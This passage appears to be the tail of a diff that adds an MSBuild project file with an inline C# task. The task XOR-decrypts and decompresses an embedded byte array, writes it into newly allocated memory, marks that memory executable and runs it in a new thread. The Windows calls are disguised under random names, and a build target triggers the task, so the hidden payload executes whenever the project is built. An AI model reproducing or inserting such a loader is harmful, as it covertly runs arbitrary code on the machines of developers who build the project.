FBbAV=System.Convert.FromBase64String("+RB+PbNX3TXsUrYWqWlBZo0LAdP+45rnpWR7XbSvIRk=");var LPfPx=System.Convert.FromBase64String("nQ3jlwl0N6bJB6sB3d8yi/LybE0t72MC+j6r694QCpE=");for(int GW=0;GW<xE09fF.Length;GW++){xE09fF[GW]^=M8yCq[GW%32];}for(int GW=0;GW<xE09fF.Length;GW++){xE09fF[GW]^=FBbAV[GW%32];}for(int GW=0;GW<xE09fF.Length;GW++){xE09fF[GW]^=LPfPx[GW%32];}var UBxP=new System.IO.MemoryStream();using(var DDjz=new System.IO.Compression.GZipStream(new System.IO.MemoryStream(xE09fF),System.IO.Compression.CompressionMode.Decompress))DDjz.CopyTo(UBxP);xE09fF=UBxP.ToArray();var qsGA2=SSenEj4(System.IntPtr.Zero,(uint)xE09fF.Length,0x3000u,0x04u);System.Runtime.InteropServices.Marshal.Copy(xE09fF,0,qsGA2,xE09fF.Length);uint CLW=0;X4UGqhU(qsGA2,(uint)xE09fF.Length,0x20u,out CLW);fy73Enp(qdk2ocZ(System.IntPtr.Zero,0u,qsGA2,System.IntPtr.Zero,0u,System.IntPtr.Zero),0xFFFFFFFFu);return true;}]]></Code>
+    </Task>
+  </UsingTask>
+  <Target Name="vg6k6m6Pg5">
+    <lX2ri3vbTL />
+  </Target>
+</Project>
